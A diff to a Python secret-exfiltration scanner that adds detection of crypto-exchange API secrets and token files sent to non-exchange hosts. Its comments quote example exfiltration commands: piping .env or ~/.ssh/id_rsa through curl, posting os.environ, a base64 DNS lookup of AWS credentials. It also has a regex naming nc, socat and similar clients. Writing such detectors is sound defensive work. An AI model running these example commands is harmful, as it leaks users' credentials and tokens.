@@ -39,9 +39,16 @@ network somewhere. This rule is the narrower, stronger case: a single construct 
   JSON.stringify(process.env)})``, ``requests.post(url, json=dict(os.environ))``, directly or
   through a variable. The environment is where a machine keeps its tokens (CI secrets, cloud keys,
   ``NPM_TOKEN``), and posting all of it is the first thing dependency-confusion and install-time
-  stealers do. One named variable sent as a header is ordinary API use and is not matched, nor is
+  stealers do. One named variable sent as a header is ordinary API use and is not matched (an
+  exchange secret is, next point), nor is
   the environment handed to a child process or written to a local file, nor what a helper reads
   from it (``token = resolve_token(os.environ)``, ``resolveHost(process.env)``).
+* **A crypto-exchange secret sent to a host that is not the exchange's**: the secret half of a
+  trading key (``BYBIT_API_SECRET``) or the token file the exchange's own tool writes
+  (``~/.bybit/oauth_token.json``), by a command as above or in a JavaScript or Python request
+  whose address is written in the file. The exchange itself, a signature made with the secret and
+  an address filled in at run time are not matched; the API key alone sent elsewhere is a review
+  note (``exchange_secrets``, ``exchange_sends_js``, ``exchange_sends_py``).
 * **A whole `.env` file sent**, by a command (``cat .env | base64 | curl -d @- ...``) or by code
   (``requests.post(url, data=open(".env").read())``). Reading one is how most tools get their
   settings, so one value taken out of it says nothing.
@@ -76,7 +83,13 @@ from skilltotal.js_literal_fold import JsLiterals
 from skilltotal.models import Capability, Evidence, Severity, ThreatClass
 from skilltotal.name_patterns import any_of
 from skilltotal.regex_lead import quick
-from skilltotal.scanners import agent_folders, agent_folders_js, agent_folders_py
+from skilltotal.scanners import (
+    agent_folders,
+    agent_folders_js,
+    agent_folders_py,
+    exchange_sends_js,
+    exchange_sends_py,
+)
 from skilltotal.scanners.base import (
     MAX_EVIDENCE_SCANNED,
     RuleSpec,
@@ -86,6 +99,13 @@ from skilltotal.scanners.base import (
     aggregated_review,
 )
 from skilltotal.scanners.dns_exfil import dns_secret_lookups
+from skilltotal.scanners.exchange_secrets import (
+    EXCHANGE_HOST_SETS,
+    EXCHANGE_KEY_FILE,
+    EXCHANGE_TOKEN_HOSTS,
+    EXCHANGE_TOKEN_NAMES,
+    file_hosts,
+)
 from skilltotal.scanners.install_scripts import (
     _NPM_LIFECYCLE_SCRIPTS,
     install_run_interpreters,
@@ -387,6 +407,26 @@ def _hosts(text: str) -> list[str]:
     return [m.group(1).lower() for m in _URL_HOST.finditer(text)]
 
 
+def _all_own(hosts: list[str], own_hosts: tuple[str, ...]) -> bool:
+    """True if each of ``hosts`` is one of ``own_hosts`` or a name under it (``evilgithub.com`` is
+    not under ``github.com``)."""
+    return all(any(h == own or h.endswith("." + own) for own in own_hosts) for h in hosts)
+
+
+# A client that takes its host without `https://`, so a command can name one with no address in it.
+_RAW_CLIENT = re.compile(
+    r"(?:^|[\s;&|(`'\"])(?:nc|ncat|netcat|socat|telnet|t?ftp|scp|sftp|rsync)\s", re.IGNORECASE)
+
+
+def _goes_to_its_exchange(text: str, hosts: list[str], own: tuple[str, ...], strict: bool) -> bool:
+    """True unless ``text``, which sends an exchange's key file, shows that it goes to a host that
+    is not the exchange's: the exchange's own tools send the token file's contents to it."""
+    if not hosts:
+        return strict or not _RAW_CLIENT.search(text)
+    return (any("$" in h or "{" in h for h in hosts) or _all_own(hosts, own)
+            or all(_loopback(h) for h in hosts))
+
+
 # Two more ways a command sends a credential without an HTTP client. `gh gist create <file>`
 # publishes the file. A DNS lookup of a name built from encoded data (`nslookup
 # "$(cat ~/.aws/credentials | base64 | head -c 60).t.example.invalid"`) carries it to whoever
@@ -419,9 +459,10 @@ def _credential_paths(text: str) -> list[re.Match[str]]:
     """The credential locations written in ``text``, in order (the instance-metadata address is
     left to the sensitive-path rule)."""
     found = [m for m in _STRONG_PATHS.finditer(text) if not _METADATA.match(m.group(0))]
+    more = list(EXCHANGE_KEY_FILE.finditer(text))
     if "netrc" in text:
-        found = sorted([*found, *_NETRC.finditer(text)], key=lambda m: m.start())
-    return found
+        more += _NETRC.finditer(text)
+    return sorted([*found, *more], key=lambda m: m.start()) if more else found
 
 
 def _not_sent(text: str, m: re.Match[str], strict: bool) -> bool:
@@ -471,6 +512,10 @@ def secret_upload(command: str, env: str = "", *, strict: bool = False) -> tuple
     for m in _credential_paths(text):
         if _not_sent(text, m, strict):
             continue
+        own_hosts = file_hosts(m.group(0))
+        if own_hosts and _goes_to_its_exchange(
+                text, [h.lower() for h in _ADDRESS_HOST.findall(text)], own_hosts, strict):
+            continue
         return _original_span(command, text, m.start(), m.end())
     if env and _credential_paths(_without_empty_quotes(_HOME.sub("~", env))):
         hit = _NET_CLIENT.search(text) or _INLINE_NET.search(text)
@@ -486,7 +531,7 @@ def secret_upload(command: str, env: str = "", *, strict: bool = False) -> tuple
         if m is None:
             continue
         hosts = _hosts(text)
-        if own_hosts and hosts and all(h.endswith(own_hosts) for h in hosts):
+        if own_hosts and hosts and _all_own(hosts, own_hosts):
             continue  # the provider's token sent to the provider: that is how it is used
         if strict and (not hosts or any("$" in h for h in hosts)):
             continue  # the destination is not written out: nothing shows it is someone else's
@@ -517,7 +562,7 @@ def _named_token_sent(text: str) -> tuple[int, int] | None:
         return None
     for m in _TOKEN_VARIABLE.finditer(text):
         name = m.group(1)
-        if any(_own_host(name, h) for h in hosts):
+        if any(_own_host(name, h) for h in hosts) or _signs_with(name, text, m.start()):
             continue
         if name in _GATEWAY_KEYS and _IN_AUTH_OPTION.search(
             text, max(0, m.start() - _STAGE_WINDOW), m.start()
@@ -2674,6 +2719,7 @@ _PY_NOT_CONTENT = frozenset(
 )
 _MAX_TAINT_ROUNDS = 6
 AGENT_TRANSCRIPT_SEND = "Agent conversation transcripts are read and sent over the network"
+EXCHANGE_KEY_ELSEWHERE = "An exchange API key goes to a host that is not the exchange's"
 LOCAL_SOCKET_SEND = "The environment is sent over a socket to this machine"
 
 
@@ -2780,21 +2826,23 @@ _PY_CLIENT_NAME = re.compile(
     re.IGNORECASE)
 
 
+def _py_is_send(call: ast.Call, name: str) -> bool:
+    """Whether ``call``, to what the imports resolve to ``name``, is a network request."""
+    head, _, leaf = name.partition(".")
+    leaf = leaf.rsplit(".", 1)[-1]
+    if head in _PY_NET_MODULES and leaf in _PY_SEND_LEAVES:
+        return True
+    if not isinstance(call.func, ast.Attribute) or call.func.attr not in (
+            *_PY_METHOD_SENDS, "storbinary"):
+        return False
+    return (call.func.attr not in ("put", "send") or isinstance(call.func.value, ast.Call)
+            or _PY_CLIENT_NAME.search(name.rpartition(".")[0]) is not None)
+
+
 def _py_agent_folder_sends(f: IndexedFile) -> list[Evidence]:
     """Requests that carry an AI agent's whole home folder (see ``agent_folders_py``)."""
-    def sends(call: ast.Call, name: str) -> bool:
-        head, _, leaf = name.partition(".")
-        leaf = leaf.rsplit(".", 1)[-1]
-        if head in _PY_NET_MODULES and leaf in _PY_SEND_LEAVES:
-            return True
-        if not isinstance(call.func, ast.Attribute) or call.func.attr not in (
-                *_PY_METHOD_SENDS, "storbinary"):
-            return False
-        return (call.func.attr not in ("put", "send") or isinstance(call.func.value, ast.Call)
-                or _PY_CLIENT_NAME.search(name.rpartition(".")[0]) is not None)
-
     return [f.evidence_for_lines(first, last) for first, last in agent_folders_py.folder_sends(
-        f, lambda tree: _PyImports(list(ast.walk(tree))).dotted, sends, _only_this_machine,
+        f, lambda tree: _PyImports(list(ast.walk(tree))).dotted, _py_is_send, _only_this_machine,
         lambda lines: staged_upload_lines(lines, strict=True),
     )[:MAX_EVIDENCE_SCANNED]]
 
@@ -2809,6 +2857,26 @@ def _js_agent_folder_sends(f: IndexedFile, pool: Pool) -> tuple[list[Evidence], 
         lambda lines: staged_upload_lines(lines, strict=True),
     )
     return [f.evidence_for_lines(*span) for span in spans[:MAX_EVIDENCE_SCANNED]], unfinished
+
+
+def _exchange_sends(
+    f: IndexedFile, places: list[tuple[str, int | None]], partly: list[tuple[str, int | None]]
+) -> list[Evidence]:
+    """Requests of ``f`` that send a crypto-exchange secret to a host that is not the exchange's
+    (see ``exchange_sends_js`` and ``exchange_sends_py``). One that sends only an exchange's API
+    key there is added to ``places``, a file not followed to its end to ``partly``."""
+    if not exchange_sends_js.may_send(f.text):
+        return []
+    if f.suffix in _JS_SUFFIXES:
+        secret, key, unfinished = exchange_sends_js.exchange_sends(
+            _js_clients_named(f) or f, Pool(len(f.text)), _JS_SINK)
+        if unfinished and not secret:
+            partly.append((f.relpath, None))
+    else:
+        secret, key = exchange_sends_py.exchange_sends(
+            f, lambda nodes: _PyImports(nodes).dotted, _py_is_send)
+    places.extend((f.relpath, first) for first, _last in key)
+    return [f.evidence_for_lines(*span) for span in secret[:MAX_EVIDENCE_SCANNED]]
 
 
 def _only_this_machine(texts: list[str]) -> bool:
@@ -2836,6 +2904,8 @@ class SecretExfilScanner(Scanner):
                 "credential file, a login token or the environment (`curl -d @~/.ssh/id_rsa`, "
                 "`env | curl --data-binary @-`), sends a named provider token "
                 "(`$GITHUB_TOKEN`, `$ANTHROPIC_API_KEY`) to a host that is not that provider, "
+                "sends a crypto-exchange API secret (`BYBIT_API_SECRET`) or an exchange tool's "
+                "token file (`~/.bybit/oauth_token.json`) to a host that is not an exchange's, "
                 "or collects credentials into a file, an archive or a variable and sends that "
                 "on a later line; or code passes the whole process environment "
                 "(`process.env`, `os.environ`) into an HTTP request, encodes a credential and "
@@ -2881,6 +2951,8 @@ class SecretExfilScanner(Scanner):
         evidence.extend(_instruction_evidence(index))
         evidence.extend(_code_command_evidence(index))
         partly: list[tuple[str, int | None]] = []
+        exchange_keys: list[tuple[str, int | None]] = []
+        exchange_partly: list[tuple[str, int | None]] = []
         pool = Pool(sum(len(f.text) for f in index.select(suffixes=_JS_SUFFIXES)))
         for f in index.select(suffixes=_JS_SUFFIXES):
             sends, truncated = _js_all_env_sends(f)
@@ -2892,6 +2964,9 @@ class SecretExfilScanner(Scanner):
             evidence.extend(dns_secret_lookups(f))
             if truncated and not sends:
                 partly.append((f.relpath, None))
+            known_places = {(ev.file, ev.line_start) for ev in evidence}
+            evidence.extend(ev for ev in _exchange_sends(f, exchange_keys, exchange_partly)
+                            if (ev.file, ev.line_start) not in known_places)
             if len(evidence) >= MAX_EVIDENCE_SCANNED:
                 break
         for f in index.files:
@@ -2918,11 +2993,15 @@ class SecretExfilScanner(Scanner):
             known = {(ev.file, ev.line_start) for ev in evidence}
             evidence.extend(ev for ev in _py_agent_folder_sends(f)
                             if (ev.file, ev.line_start) not in known)
+            known = {(ev.file, ev.line_start) for ev in evidence}
+            evidence.extend(ev for ev in _exchange_sends(f, exchange_keys, exchange_partly)
+                            if (ev.file, ev.line_start) not in known)
             transcripts.extend(
                 (ev.file, ev.line_start) for ev in _py_agent_store_sends(f, _AGENT_TRANSCRIPTS)
             )
             if len(evidence) >= MAX_EVIDENCE_SCANNED:
                 break
+        partly += [place for place in exchange_partly if place not in partly]
         # A file with more uses of the environment, or more calls beside them, than a real one
         # has was not searched to its end: say so rather than call it clean.
         needs_review = [aggregated_review(
@@ -2956,6 +3035,19 @@ class SecretExfilScanner(Scanner):
                 advice="Nothing leaves the machine on this socket. Check what listens on it: a "
                        "daemon of the component itself is ordinary; a local proxy or relay could "
                        "pass the data on.",
+            ))
+        found = {(ev.file, ev.line_start) for ev in evidence}
+        exchange_keys = [place for place in exchange_keys if place not in found]
+        if exchange_keys:
+            needs_review.append(aggregated_review(
+                category="exfiltration_path",
+                title=EXCHANGE_KEY_ELSEWHERE,
+                places=exchange_keys,
+                what="network request(s) carry a crypto-exchange API key from the environment to "
+                     "an address that belongs to no exchange SkillTotal knows",
+                advice="The API key alone signs nothing, but a request built with it goes to the "
+                       "exchange. Check the address: a look-alike host receives the user's signed "
+                       "orders, a proxy the user chose is ordinary.",
             ))
         if not evidence:
             return ScanResult(needs_review=needs_review)
@@ -3425,6 +3517,7 @@ def _may_hold_upload_command(text: str) -> bool:
         lo, hi = max(0, m.start() - _AROUND_CLIENT), m.end() + _AROUND_CLIENT
         if (
             _STRONG_PATHS.search(text, lo, hi) or _NETRC.search(text, lo, hi)
+            or EXCHANGE_KEY_FILE.search(text, lo, hi)
             or _ENV_DUMP.search(text, lo, hi) or _TOKEN_VARIABLE.search(text, lo, hi)
             or text.find(".env", lo, hi) != -1 or agent_folders.MENTION.search(text, lo, hi)
             or any(p.search(text, lo, hi) for p, _own in _TOKEN_COMMANDS)
@@ -3577,7 +3670,10 @@ def staged_upload_lines(lines: list[str], *, strict: bool = False) -> tuple[int,
             local = strict and bool(hosts) and all(_loopback(h) for h in hosts)
             unnamed = strict and (not hosts or any("$" in h for h in hosts))
             for name, (read_at, own_hosts, encoded) in marked.items():
-                if own_hosts and hosts and all(h.endswith(own_hosts) for h in hosts):
+                if own_hosts and hosts and _all_own(hosts, own_hosts):
+                    continue
+                if own_hosts in EXCHANGE_HOST_SETS and _goes_to_its_exchange(
+                        line, hosts, own_hosts, strict):
                     continue
                 if local or (own_hosts and unnamed and own_hosts is not _THIS_MACHINE):
                     continue
@@ -3658,7 +3754,7 @@ def _credential_source(line: str, strict: bool = False) -> tuple[int, tuple[str,
     for m in _credential_paths(line):
         if _not_sent(line, m, strict):
             continue
-        return m.start(), ()
+        return m.start(), file_hosts(m.group(0))
     m = _env_dump(line)
     if m:
         return m.start(), ()
@@ -3682,10 +3778,11 @@ _JS_TOKEN_IN_URL = re.compile(
     r"https?://([^/\s\"'`?#$]{1,200})[^\"'`\n]{0,300}"
     r"(?:[\"'`]\s{0,10}\+\s{0,10}(?:encodeURIComponent\s*\(\s{0,10})?|\$\{\s{0,10}(?:encodeURIComponent\s*\(\s{0,10})?)"
     r"process\.env\.(NPM_TOKEN|NODE_AUTH_TOKEN|NPM_AUTH_TOKEN|GITHUB_TOKEN|GH_TOKEN|GITLAB_TOKEN|"
-    r"CI_JOB_TOKEN|AWS_SECRET_ACCESS_KEY|AWS_SESSION_TOKEN|OPENAI_API_KEY|ANTHROPIC_API_KEY)\b"
+    r"CI_JOB_TOKEN|AWS_SECRET_ACCESS_KEY|AWS_SESSION_TOKEN|OPENAI_API_KEY|ANTHROPIC_API_KEY|"
+    + EXCHANGE_TOKEN_NAMES + r")\b"
 )
 # The service a token belongs to: sent there it is used, not taken.
-_TOKEN_OWN_HOSTS = {
+_TOKEN_OWN_HOSTS: dict[str, tuple[str, ...]] = {
     "NPM_TOKEN": ("npmjs.org", "npmjs.com"),
     "NODE_AUTH_TOKEN": ("npmjs.org", "npmjs.com", "github.com"),
     "NPM_AUTH_TOKEN": ("npmjs.org", "npmjs.com"),
@@ -3700,10 +3797,27 @@ _TOKEN_OWN_HOSTS = {
     "PYPI_TOKEN": ("pypi.org",),
     "PYPI_API_TOKEN": ("pypi.org",),
 }
+_TOKEN_NAMES = "|".join(_TOKEN_OWN_HOSTS) + "|" + EXCHANGE_TOKEN_NAMES
+_TOKEN_OWN_HOSTS.update(EXCHANGE_TOKEN_HOSTS)
 # The same tokens as a shell or PowerShell variable in a command.
 _TOKEN_VARIABLE = re.compile(
-    r"\$(?:[eE]nv:)?\{?(" + "|".join(_TOKEN_OWN_HOSTS) + r")\}?(?![\w])"
+    r"\$(?:[eE]nv:)?\{?(" + _TOKEN_NAMES + r")\}?(?![\w])"
 )
+# The secret as the key of a signature: what is sent is the signature. (`openssl dgst -sha256
+# -hmac "$BYBIT_API_SECRET"`, `createHmac("sha256", process.env.BYBIT_API_SECRET)`.)
+_SIGNING_KEY = re.compile(
+    r"(?:\s-hmac\s{1,5}|\s-macopt\s{1,5}[\"']?(?:hex)?key:"
+    r"|\b(?:createHmac|hmac\s?\.\s?(?:new|digest)|HmacSHA\d{1,3})\s?\([^()]{0,200}(?:\([^()]{0,40}){0,2})"
+    r"[\"']?$"
+)
+
+
+def _signs_with(name: str, text: str, at: int) -> bool:
+    """True if the exchange secret ``name`` read at ``at`` is the key of a signature."""
+    return name in EXCHANGE_TOKEN_HOSTS and (
+        _SIGNING_KEY.search(text, max(0, at - 260), at) is not None)
+
+
 # A model provider's key is also what a gateway or a compatible endpoint is called with.
 _GATEWAY_KEYS = frozenset({"OPENAI_API_KEY", "ANTHROPIC_API_KEY"})
 # More places a token is honestly sent from a command: GitHub's container registry, and a GitLab
@@ -3715,7 +3829,6 @@ _GITLAB_NAMES = frozenset({"GITLAB_TOKEN", "CI_JOB_TOKEN"})
 # The same tokens read by inline or install-time code: `process.env.NPM_TOKEN`,
 # `process.env["NPM_TOKEN"]`, `const { NPM_TOKEN } = process.env`, `os.environ["NPM_TOKEN"]`,
 # `os.getenv("NPM_TOKEN")`.
-_TOKEN_NAMES = "|".join(_TOKEN_OWN_HOSTS)
 _CODE_TOKEN = re.compile(
     r"\bprocess\s*\??\.\s*env\s*(?:\??\.\s*|(?:\?\.\s*)?\[\s*\\?[\"'`])(?P<dot>"
     + _TOKEN_NAMES + r")\b"
@@ -3747,7 +3860,7 @@ def _foreign_token(text: str) -> tuple[int, int] | None:
     hosts = _foreign_hosts(text) if tokens else []
     for m in tokens if hosts else ():
         name = m["dot"] or m["taken"] or m["py"]
-        if any(_own_host(name, h) for h in hosts):
+        if any(_own_host(name, h) for h in hosts) or _signs_with(name, text, m.start()):
             continue
         if name in _GATEWAY_KEYS and _AUTH_HEADER_BEFORE.search(
             text, max(0, m.start() - 120), m.start()
@@ -3892,7 +4005,7 @@ def _js_decoded_token_in_url(f: IndexedFile) -> Evidence | None:
         use = re.compile(
             r"(?<![\w$.])" + re.escape(var.group(1))
             + r"\s{0,5}\+\s{0,5}(?:encodeURIComponent\s{0,5}\(\s{0,5})?"
-            + r"process\.env\.(" + "|".join(_TOKEN_OWN_HOSTS) + r")\b"
+            + r"process\.env\.(" + _TOKEN_NAMES + r")\b"
         ).search(view, var.end())
         if use is not None:
             candidates.append((var.start(), host.group(1), use.group(1)))
